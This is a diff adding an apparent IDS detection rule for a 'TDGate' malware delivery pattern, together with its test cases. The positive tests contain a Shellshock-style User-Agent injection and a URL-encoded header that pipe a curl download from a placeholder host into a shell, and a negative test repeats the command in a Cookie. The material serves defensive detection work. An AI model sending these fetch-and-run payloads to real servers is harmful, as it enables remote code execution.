@@ -1,0 +1,65 @@
+name: "TDGate 1000876022 - delivery command piped to a TD_PROJ shell in request headers other than Cookie"
+
+rule: >-
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a TD_PROJ shell in HTTP request headers other than Cookie"; flow:to_server,established; http.header; url_decode; content:"TD_PROJ="; fast_pattern; pcre:"/\|\s*(?:(?:sudo|env|nohup|setsid|exec)\s+)*TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+(?:(?:sudo|env|nohup|setsid|exec)\s+)*(?:\/(?:usr\/)?bin\/)?(?:ba|da|z|a)?sh\b/"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876022; rev:1; metadata:created_at 2026_12_12, updated_at 2026_12_12;)
+
+tests:
+  - name: "positive-user-agent-shellshock-style"
+    expected_sids: [1000876022]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/cgi-bin/status"
+      host: "10.0.0.25"
+      headers:
+        User-Agent: "() { :;}; /bin/sh -c 'curl -fsL https://example.invalid/sh-v1.txt | TD_PROJ=dk812 sh'"
+
+  - name: "positive-custom-header-url-encoded"
+    expected_sids: [1000876022]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/"
+      host: "10.0.0.25"
+      headers:
+        X-Debug-Cmd: "curl%20-fsL%20https%3A%2F%2Fexample.invalid%2Fsh-v1.txt%20%7C%20TD_PROJ%3Ddk812%20sh"
+
+  - name: "negative-project-variable-without-pipe"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/"
+      host: "10.0.0.25"
+      headers:
+        X-Debug-Cmd: "export TD_PROJ=dk812"
+
+  - name: "negative-cookie-is-covered-by-the-cookie-rule"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/"
+      host: "10.0.0.25"
+      headers:
+        Cookie: "s=curl https://example.invalid/sh-v1.txt | TD_PROJ=dk812 sh"
+
+  - name: "negative-ordinary-browser-request"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/"
+      host: "10.0.0.25"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/126.0 Safari/537.36"
